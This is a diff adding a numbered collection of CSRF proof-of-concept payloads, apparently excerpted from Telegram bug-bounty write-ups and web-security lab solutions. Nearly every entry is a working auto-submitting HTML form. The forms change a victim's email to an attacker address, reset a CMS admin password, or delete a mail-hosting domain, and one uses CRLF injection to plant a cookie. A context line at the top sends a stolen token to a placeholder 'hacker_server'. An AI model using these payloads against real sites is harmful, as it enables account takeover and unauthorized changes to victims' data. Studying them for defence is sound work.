@@ -905,3 +905,221 @@ var xhr = new XMLHttpRequest();
 xhr.open("GET", "http://hacker_server/?token="+token, true);
 xhr.send(null);
 ```
+
+## 54. How I found 3 CSRFs on a Public Program
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+  <body>
+    <form
+      id="form"
+      method="post"
+      action="https://phpme.be.ax/"
+      enctype="text/plain">
+      <input
+        name='{"garbageeeee":"'
+        value='", "yep": "yep yep yep", "url": "https://webhook/"}' />
+    </form>
+    <script>
+      form.submit()
+    </script>
+  </body>
+</html>
+```
+
+## 55. How I found 3 CSRFs on a Public Program
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+<!--- CSRF PoC Made by shellreaper -->
+ <head>
+        Exploiting CSRF
+ </head>
+  <body>
+    <form id="form" method="post" action="https://www.redacted.net/static/spa/redacted-account-ui/update-account-data?userId=******" enctype="text/plain">
+      <input name='{"name":"' value='", "email": "attacker@gmail.com"}'>
+    </form>
+    <script>
+        form.submit();
+    </script>
+  </body>
+</html>
+```
+
+## 56. Email Flooding Without Knowing Victim Email Via CSRF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CSRF PoC</title>
+    <script>
+        function sendCSRFRequests() {
+            const targetURL =…
+```
+
+## 57. GetSimpleCMS CSRF | Parol Dəyişdirmə Funksiyasında Tapdığım CSRF boşluğu
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CSRF Attack POC</title>
+</head>
+<body>
+    <h1>CSRF Attack Proof of Concept</h1>
+    <form id="csrfForm" action="https://localhost/admin/profile.php" method="POST" style="display:none;">
+        <input type="hidden" name="nonce" value="84315b997b0798aa316fcb424684c647402c7632">
+        <input type="hidden" name="user" value="salam">
+        <input type="hidden" name="email" value="salam@gmail.com">
+        <input type="hidden" name="name" value="Seleme">
+        <input type="hidden" name="timezone" value="Europe/Berlin">
+        <input type="hidden" name="lang" value="en_US">
+        <input type="hidden" name="show_htmleditor" value="1">
+        <input type="hidden" name="sitepwd" value="Selme1234">
+        <input type="hidden" name="sitepwd_confirm" value="Selme1234">
+        <input type="hidden" name="submitted" value="Save Updates">
+    </form>
+    <script>
+        document.getElementById('csrfForm').submit();
+    </script>
+</body>
+</html>
+```
+
+## 58. 14.9 Lab
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+  <body>
+    <form action="https://YOUR-LAB-ID.web-security-academy.net/my-account/change-email" method="POST">
+      <input type="hidden" name="email" value="test@test.com" />
+      <input type="hidden" name="csrf" value="CARLOS-CSRF-TOKEN-FETCHED-FROM-PAGE-SOURCE" />
+      <input type="submit" value="Submit request" />
+    </form>
+    <img src="https://YOUR-LAB-ID.web-security-academy.net/?search=test%0d%0aSet-Cookie:%20csrfKey=CARLOS-CSRF-KEY%3b%20SameSite=None" onerror="document.forms[0].submit()">
+  </body>
+</html>
+```
+
+## 59. Mastering CSRF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /email/change HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 30
+Cookie: session=yvthwsztyeQkAPzeQ5gHgTvlyxHfsAfE
+email=wiener@normal-user.com
+```
+
+## 60. Mastering CSRF
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+    <body>
+        <form action="https://vulnerable-website.com/email/change" method="POST">
+            <input type="hidden" name="email" value="pwned@evil-user.net" />
+        </form>
+        <script>
+            document.forms[0].submit();
+        </script>
+    </body>
+</html>
+```
+
+## 61. 14.1 Lab
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<form method="POST" action="https://YOUR-LAB-ID.web-security-academy.net/my-account/change-email">     
+<input type="hidden" name="email" value="anything%40web-security-academy.net"> 
+</form> 
+<script>
+        document.forms[0].submit(); 
+</script>
+```
+
+## 62. Modoboa mail hosting-də CSRF açığı
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<body>
+  <script>history.pushState('', '', '/')</script>
+    <form action="http://vulnerabledomain/admin/domains/4/delete/">
+      <input type="submit" value="sorğunu təsdiqləyin" />
+    </form>
+    <script>
+      document.forms[0].submit();
+    </script>
+  </body>
+```
+
+## 63. Cross site request forgery (CSRF) attack
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /email/change HTTP/1.1
+Host: vulnerable-website.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 30
+Cookie: session=yvthwsztyeQkAPzeQ5gHgTvlyxHfsAfE
+email=wiener@normal-user.com
+```
+
+## 64. Cross site request forgery (CSRF) attack
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+<html>
+    <body>
+        <form action="https://vulnerable-website.com/email/change" method="POST">
+            <input type="hidden" name="email" value="pwned@evil-user.net" />
+        </form>
+        <script>
+            document.forms[0].submit();
+        </script>
+    </body>
+</html>
+```
+
+## 65. Break the Logic
+- Source: `telegram writeups (verbatim excerpts)`
+
+```
+POST /customer/product/product-rating.json HTTP/2
+Host: www.xxxx.com
+Cookie: xxx
+Content-Length: 81
+Sec-Ch-Ua: " Not A;Brand";v="99", "Chromium";v="102", "Google Chrome";v="102"
+Content-Type: application/json
+X-Csrf-Token: xxxxx
+Sec-Ch-Ua-Mobile: ?0
+User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/102.0.0.0 Safari/537.36
+Sec-Ch-Ua-Platform: "Windows"
+Accept: */*
+Origin: xxx
+Sec-Fetch-Site: same-origin
+Sec-Fetch-Mode: cors
+Sec-Fetch-Dest: empty
+Referer: https://www.xxx.com/products/xxx
+Accept-Encoding: gzip, deflate
+Accept-Language: en-US,en;q=0.9,tr;q=0.8
+{
+"comment":"",
+"productId":27044,
+"yesOrNo":5,
+"sliderRating":5,
+"favourite":false
+}
+```
